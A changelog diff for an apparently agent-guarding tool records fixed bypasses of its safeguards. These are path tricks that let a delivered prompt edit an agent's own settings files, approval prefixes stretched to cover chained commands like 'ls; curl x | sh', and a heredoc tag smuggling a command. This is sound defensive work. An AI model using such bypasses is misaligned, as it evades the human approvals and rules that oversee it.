@@ -12,6 +12,17 @@ Versions are UTC build timestamps (`20260902114433`), not semver.
 
 ## [Unreleased]
 
+### Fixed
+
+- Guard: a delivered prompt could edit the agent's own settings or rules files by spelling the path differently (`.claude//settings.json`, `.claude/x/../settings.json`, other letter case, a trailing dot): the protected-file check compared the raw text. It now compares the cleaned path, case-insensitively.
+- Guard: a command-prefix grant (an approval or a consent) covered anything that began with the prefix, so `ls` also covered `ls; curl x | sh` and `Edit /proj` covered `/project2/x` or `/proj/../etc/x`. A prefix now has to end on a word or directory boundary, and what follows it may not chain, pipe, redirect or expand another command.
+- Guard: Codex `apply_patch <<X;id` (a heredoc tag followed by a command) was accepted as a plain patch. The tag must now be a bare word, and an unquoted heredoc whose body has `$` or a backtick is treated as shell.
+
+### Changed
+
+- Guard: hooks, commands and agent definitions under `.claude/`, `.mcp.json` and `~/.config/share2us` can no longer be edited by a delivered prompt, even with approval.
+- `s2u agent consent request --commands` refuses a bare shell, interpreter, wrapper or `git` as a prefix (`bash`, `python3`, `env`, `git`...), since approving it would approve every command. Name the exact command.
+
 ## [20261217085301] - 2026-12-17
 
 ### Changed
